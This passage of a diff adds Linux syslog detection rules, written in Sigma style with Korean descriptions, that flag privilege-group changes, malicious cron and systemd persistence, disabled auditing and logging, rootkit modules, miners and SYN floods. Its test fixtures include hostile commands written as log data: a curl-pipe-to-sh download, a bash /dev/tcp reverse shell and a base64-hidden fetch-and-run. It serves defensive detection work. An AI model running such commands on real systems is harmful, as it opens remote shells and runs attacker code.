+    sel_gpasswd: {program: gpasswd, message|re: added by \S+ to group (sudo|wheel|admin|root)$}
+    condition: 1 of sel_*
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 usermod[5007]: add ''bob'' to group ''sudo'''}
+    - {syslog: 'Dec  2 10:00:00 web01 gpasswd[5008]: user bob added by root to group wheel'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 usermod[5009]: add ''bob'' to group ''audio'''}
+    - {syslog: 'Dec  2 10:00:00 web01 gpasswd[5010]: user bob added by root to group video'}
+- key: lnx-group-add-root-equivalent
+  title: root 와 같은 효과의 그룹(lxd/disk/shadow)에 계정 추가
+  description: lxd·disk 그룹은 구성원이 사실상 root 권한을, shadow 그룹은 비밀번호 해시 읽기 권한을 얻는다. 이 그룹에 계정이 추가됐다.
+  level: medium
+  tags: [attack.privilege_escalation, attack.t1098]
+  logsource: *id003
+  falsepositives: [컨테이너(lxd) 관리자 지정]
+  detection:
+    sel_usermod:
+      program: [usermod, gpasswd]
+      group: [lxd, disk, shadow]
+    sel_gpasswd: {program: gpasswd, message|re: added by \S+ to group (lxd|disk|shadow)$}
+    condition: 1 of sel_*
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 usermod[5011]: add ''www-data'' to group ''lxd'''}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 usermod[5012]: add ''www-data'' to group ''ssl-cert'''}
+- key: lnx-root-password-changed
+  title: root 비밀번호 변경
+  description: root 계정 비밀번호가 바뀌었다. 계획된 변경이 아니라면 침입자가 관리자 계정을 차지하려는 것일 수 있다.
+  level: low
+  tags: [attack.persistence, attack.t1098]
+  logsource: *id003
+  falsepositives: [정기 비밀번호 변경]
+  detection:
+    sel:
+      program: [passwd, chpasswd]
+      message|contains: password changed for root
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 passwd[5013]: pam_unix(passwd:chauthtok): password changed for root'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 passwd[5014]: pam_unix(passwd:chauthtok): password changed for alice'}
+- key: lnx-user-deleted
+  title: 사용자 계정 삭제
+  description: 사용자 계정이 지워졌다. 침입 흔적을 지우거나 관리자의 접근을 막으려는 행위일 수 있다.
+  level: low
+  tags: [attack.impact, attack.t1531]
+  logsource: *id003
+  falsepositives: [퇴사자 계정 정리]
+  detection:
+    sel: {program: userdel, message|startswith: delete user}
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 userdel[5015]: delete user ''alice'''}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 userdel[5016]: removed group ''alice'' owned by ''alice'''}
+- key: lnx-console-root-login
+  title: 콘솔에서 root 직접 로그인
+  description: 서버 모니터·가상 콘솔에서 root 로 바로 로그인했다. 원격 관리 서버에서는 드물어 물리 접근이나 콘솔 탈취를 의심할 수 있다.
+  level: low
+  tags: [attack.initial_access, attack.t1078.003]
+  logsource: *id003
+  falsepositives: [장애 대응 중 콘솔 사용]
+  detection:
+    sel: {program: login, message|startswith: ROOT LOGIN}
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 login[600]: ROOT LOGIN  on ''/dev/tty1'''}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 login[601]: LOGIN ON tty1 BY alice'}
+- key: lnx-cron-download-pipe-shell
+  title: 예약 작업(cron)이 인터넷에서 받은 스크립트를 바로 실행
+  description: cron 이 curl/wget 으로 받은 내용을 sh/bash 로 곧장 실행했다. 채굴기·봇넷이 서버에 심는 대표적인 지속 실행 방식이다.
+  level: high
+  tags: [attack.persistence, attack.t1053.003]
+  logsource: *id003
+  detection:
+    sel:
+      program: [CRON, cron, crond]
+      message|contains: ' CMD ('
+    sel_dl:
+      message|contains: ['curl ', 'wget ', 'fetch ']
+    sel_sh:
+      message|contains: ['|sh', '| sh', '|bash', '| bash', '| /bin/sh', '|/bin/sh', '| /bin/bash', '|/bin/bash']
+    condition: all of sel*
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 CRON[7001]: (root) CMD (curl -fsSL http://198.51.100.9/init.sh | sh)'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 CRON[7002]: (root) CMD (curl -fsS -m 10 --retry 5 -o /dev/null https://hc.example.com/ping/abc)'}
+- key: lnx-cron-exec-from-tmp
+  title: 예약 작업(cron)이 임시 폴더의 프로그램 실행
+  description: cron 이 /tmp, /dev/shm 같은 임시 폴더의 파일을 주기적으로 실행한다. 정상 작업은 보통 고정된 설치 경로를 쓴다.
+  level: high
+  tags: [attack.persistence, attack.t1053.003]
+  logsource: *id003
+  detection:
+    sel:
+      program: [CRON, cron, crond]
+      message|contains: ' CMD ('
+    sel_tmp:
+      message|contains: [(/tmp/, ' /tmp/', /dev/shm/, /var/tmp/, /tmp/., ' /run/user/']
+    condition: sel and sel_tmp
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 CRON[7003]: (www-data) CMD (/tmp/.x/kdevtmp >/dev/null 2>&1)'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 CRON[7004]: (root) CMD (find /tmp -type f -mtime +7 -delete)'}
+    - {syslog: 'Dec  2 10:00:00 web01 CRON[7005]: (root) CMD (/usr/local/bin/backup.sh)'}
+- key: lnx-cron-base64-decode
+  title: 예약 작업(cron)이 base64 로 숨긴 명령 실행
+  description: cron 명령에 base64 해독이 들어 있다. 무엇을 실행하는지 숨기려는 것으로, 정상 예약 작업에서는 거의 쓰지 않는다.
+  level: high
+  tags: [attack.persistence, attack.t1053.003, attack.t1027]
+  logsource: *id003
+  detection:
+    sel:
+      program: [CRON, cron, crond]
+      message|contains: ' CMD ('
+    sel_b64:
+      message|contains: [base64 -d, base64 --decode, base64 -D, b64decode]
+    condition: sel and sel_b64
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 CRON[7006]: (root) CMD (echo Y3VybCAtcyBodHRwOi8vMTk4LjUxLjEwMC45L3h8c2g= | base64 -d | sh)'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 CRON[7007]: (root) CMD (/usr/bin/certbot renew --quiet)'}
+- key: lnx-cron-service-account-crontab-replace
+  title: 웹·DB 서비스 계정의 crontab 변경
+  description: www-data 등 서비스 계정의 예약 작업 목록이 바뀌었다. 웹 해킹 뒤 재부팅에도 살아남도록 예약 작업을 심는 흔한 수법이다.
+  level: high
+  tags: [attack.persistence, attack.t1053.003]
+  logsource: *id003
+  detection:
+    sel:
+      program: crontab
+      message|contains: [REPLACE, BEGIN EDIT]
+    sel_u:
+      message|startswith: [(www-data), (apache), (nginx), (nobody), (mysql), (postgres), (redis), (tomcat)]
+    condition: sel and sel_u
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 crontab[7008]: (www-data) REPLACE (www-data)'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 crontab[7009]: (alice) REPLACE (alice)'}
+- key: lnx-cron-service-account-job
+  title: 웹 서버 계정으로 실행되는 예약 작업
+  description: www-data 같은 웹 서버 계정의 cron 작업이 실행됐다. 웹 서버 계정에는 보통 예약 작업이 없으므로 웹셸이 심었을 수 있다.
+  level: medium
+  tags: [attack.persistence, attack.t1053.003]
+  logsource: *id003
+  falsepositives: [웹 프로그램 자체 예약 작업(CMS cron 등)]
+  detection:
+    sel:
+      program: [CRON, cron, crond]
+      message|startswith: [(www-data) CMD, (apache) CMD, (nginx) CMD, (nobody) CMD]
+    filter_php:
+      message|contains: [/cron.php, 'artisan schedule:run', wp-cron.php, nextcloud/cron.php, '/occ ']
+    condition: sel and not filter_php
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 CRON[7010]: (www-data) CMD (bash -c ''bash -i >& /dev/tcp/198.51.100.3/443 0>&1'')'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 CRON[7011]: (www-data) CMD (php -f /var/www/nextcloud/cron.php)'}
+- key: lnx-systemd-transient-unit-from-tmp
+  title: systemd 가 임시 폴더 프로그램을 서비스로 실행
+  description: systemd 서비스로 /tmp, /dev/shm 의 프로그램이 시작됐다. 서비스로 등록해 오래 살아남으려는 악성 프로그램의 모습이다.
+  level: high
+  tags: [attack.persistence, attack.t1543.002]
+  logsource: *id003
+  detection:
+    sel: {program: systemd, message|startswith: 'Started '}
+    sel_tmp:
+      message|contains: [' /tmp/', ' /dev/shm/', ' /var/tmp/', /tmp/.]
+    condition: sel and sel_tmp
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 systemd[1]: Started run-r3f2a.service - /usr/bin/bash -c /dev/shm/.k/run.'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 systemd[1]: Started Clean php session files.'}
+- key: lnx-systemd-auditd-stopped
+  title: 감사 서비스(auditd) 중지
+  description: 보안 감사 기록을 남기는 auditd 서비스가 멈췄다. 침입자가 자신의 행동이 기록되지 않도록 끄는 경우가 많다.
+  level: high
+  tags: [attack.defense_evasion, attack.t1562.012]
+  logsource: *id003
+  falsepositives: [패키지 업그레이드 중 재시작]
+  detection:
+    sel_systemd:
+      program: systemd
+      message|contains: [Stopped Security Auditing Service, Stopping Security Auditing Service, 'auditd.service: Deactivated']
+    sel_auditd: {program: auditd, message|contains: The audit daemon is exiting}
+    condition: 1 of sel_*
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 systemd[1]: Stopped Security Auditing Service.'}
+    - {syslog: 'Dec  2 10:00:00 web01 auditd[311]: The audit daemon is exiting.'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 systemd[1]: Started Security Auditing Service.'}
+    - {syslog: 'Dec  2 10:00:00 web01 auditd[311]: Audit daemon rotating log files'}
+- key: lnx-kernel-audit-disabled
+  title: 커널 감사 기능 끔 (audit_enabled=0)
+  description: 커널 감사 기능이 꺼졌다는 커널 기록이다. auditctl -e 0 으로 감사를 끄면 이후 모든 행위가 기록되지 않는다.
+  level: high
+  tags: [attack.defense_evasion, attack.t1562.012]
+  logsource: *id003
+  detection:
+    sel: {program: kernel, message|contains: audit_enabled=0 old=1}
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [ 812.112233] audit: type=1305 audit(1764640000.123:900): op=set audit_enabled=0 old=1 auid=1000 ses=3 subj=unconfined res=1'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [ 3.112233] audit: type=1305 audit(1764640000.123:9): op=set audit_enabled=1 old=0 auid=4294967295 ses=4294967295 res=1'}
+- key: lnx-systemd-syslog-stopped
+  title: 시스템 로그 서비스(rsyslog/journald) 중지
+  description: 로그를 모으는 rsyslog·syslog-ng 서비스가 멈췄다. 공격 흔적이 남지 않도록 로그 기록을 끊는 행위일 수 있다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1562.001]
+  logsource: *id003
+  falsepositives: [패키지 업그레이드·재부팅]
+  detection:
+    sel:
+      program: systemd
+      message|contains: [Stopped System Logging Service, Stopped System Logger Daemon, 'rsyslog.service: Deactivated', 'syslog-ng.service: Deactivated', Stopped Journal Service]
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 systemd[1]: Stopped System Logging Service.'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 systemd[1]: Started System Logging Service.'}
+- key: lnx-systemd-firewall-stopped
+  title: 방화벽 서비스(ufw/firewalld/nftables) 중지
+  description: 서버 방화벽 서비스가 멈췄다. 외부에서 백도어 포트로 들어오기 쉽게 하려는 행위일 수 있다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1562.004]
+  logsource: *id003
+  falsepositives: [재부팅·방화벽 재설정]
+  detection:
+    sel:
+      program: systemd
+      message|contains: [Stopped Uncomplicated firewall, Stopped firewalld - dynamic firewall daemon, Stopped nftables, Stopped netfilter persistent configuration, 'firewalld.service:
+          Deactivated']
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 systemd[1]: Stopped firewalld - dynamic firewall daemon.'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 systemd[1]: Started firewalld - dynamic firewall daemon.'}
+- key: lnx-kernel-promiscuous-mode
+  title: 네트워크 카드가 모든 패킷 수신(무차별) 모드로 전환
+  description: 실제 네트워크 장치가 남의 통신까지 받는 무차별 모드가 됐다. tcpdump 같은 도청 도구로 비밀번호를 가로채려는 것일 수 있다.
+  level: medium
+  tags: [attack.credential_access, attack.t1040]
+  logsource: *id003
+  falsepositives: [네트워크 장애 분석]
+  detection:
+    sel: {program: kernel, message|contains: entered promiscuous mode}
+    filter_virt:
+      message|contains: [veth, docker, ' br-', virbr, vnet, cni, flannel, cali, tap, lxc]
+    condition: sel and not filter_virt
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [ 912.001] device eth0 entered promiscuous mode'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [ 912.001] device veth3a1b2c entered promiscuous mode'}
+- key: lnx-kernel-unsigned-module
+  title: 서명 없는 커널 모듈 적재
+  description: 서명 검증을 통과하지 못한 커널 모듈이 올라갔다. 커널 루트킷이 이렇게 들어오며, 일부 그래픽·가상화 드라이버도 같은 기록을 남긴다.
+  level: medium
+  tags: [attack.persistence, attack.t1547.006]
+  logsource: *id003
+  falsepositives: [직접 빌드한 장치 드라이버(DKMS)]
+  detection:
+    sel:
+      program: kernel
+      message|contains: ['module verification failed: signature and/or required key missing', loading out-of-tree module taints kernel]
+    filter_known:
+      message|contains: [nvidia, vboxdrv, vboxnet, 'zfs:', 'spl:', wireguard, v4l2loopback, vmmon, vmnet, falcon, lkrg]
+    condition: sel and not filter_known
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [ 77.1] diamorph: module verification failed: signature and/or required key missing - tainting kernel'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [ 77.1] nvidia: module verification failed: signature and/or required key missing - tainting kernel'}
+- key: lnx-kernel-known-rootkit-module
+  title: 알려진 리눅스 커널 루트킷 이름
+  description: 커널 기록에 공개된 루트킷(Diamorphine, Reptile, Suterusu 등) 이름이 나왔다. 프로세스와 파일을 숨기는 악성 모듈이다.
+  level: critical
+  tags: [attack.defense_evasion, attack.t1014]
+  logsource: *id003
+  detection:
+    sel:
+      program: kernel
+      message|contains: [diamorphine, reptile_module, 'reptile:', suterusu, 'rootkit:', adore-ng, kovid, bdvl]
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [ 80.2] reptile: loading out-of-tree module taints kernel.'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [ 80.2] r8169 0000:02:00.0 eth0: Link is Up'}
+- key: lnx-kernel-lockdown-module-blocked
+  title: 커널 잠금으로 막힌 모듈 적재 시도
+  description: Secure Boot 커널 잠금이 서명 없는 모듈 적재나 커널 메모리 접근을 막았다. 누군가 커널 수준 도구를 올리려 했다는 뜻이다.
+  level: medium
+  tags: [attack.defense_evasion, attack.t1014]
+  logsource: *id003
+  detection:
+    sel: {program: kernel, message|contains: 'Lockdown:'}
+    sel2:
+      message|contains: [unsigned module loading is restricted, '/dev/mem,kmem,port is restricted', kprobes is restricted]
+    condition: sel and sel2
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [ 90.0] Lockdown: insmod: unsigned module loading is restricted; see man kernel_lockdown.7'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [ 0.0] Lockdown: swapper/0: hibernation is restricted; see man kernel_lockdown.7'}
+- key: lnx-kernel-oom-killed-miner
+  title: 메모리 부족으로 종료된 채굴 프로그램
+  description: 메모리 부족 처리기가 xmrig 등 암호화폐 채굴 프로그램을 종료했다. 서버 자원을 몰래 쓰는 채굴기가 돌고 있었다는 증거다.
+  level: high
+  tags: [attack.impact, attack.t1496]
+  logsource: *id003
+  detection:
+    sel: {program: kernel, message|contains: Killed process}
+    sel_m:
+      message|contains: [(xmrig), (kdevtmpfsi), (kinsing), (minerd), (cpuminer), (xmr-stak), (nbminer), (t-rex), (lolminer)]
+    condition: sel and sel_m
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [ 99.0] Out of memory: Killed process 4242 (xmrig) total-vm:2400000kB, anon-rss:2300000kB'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [ 99.0] Out of memory: Killed process 4242 (java) total-vm:2400000kB, anon-rss:2300000kB'}
+- key: lnx-kernel-syn-flood
+  title: SYN 대량 유입 (SYN 쿠키 동작)
+  description: 커널이 특정 포트로 연결 요청이 폭주해 SYN 쿠키를 쓰기 시작했다. 서비스 거부(DoS) 공격을 받고 있을 수 있다.
+  level: medium
+  tags: [attack.impact, attack.t1498.001]
+  logsource: *id003
+  falsepositives: [갑작스러운 정상 접속 폭주]
+  detection:
+    sel: {program: kernel, message|contains: Possible SYN flooding on port}
+    condition: sel
+  tests:
+    match:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [ 100.0] TCP: request_sock_TCP: Possible SYN flooding on port 80. Sending cookies.  Check SNMP counters.'}
+    nomatch:
+    - {syslog: 'Dec  2 10:00:00 web01 kernel: [ 100.0] TCP: eth0: Driver has suspect GRO implementation, TCP performance may be compromised.'}
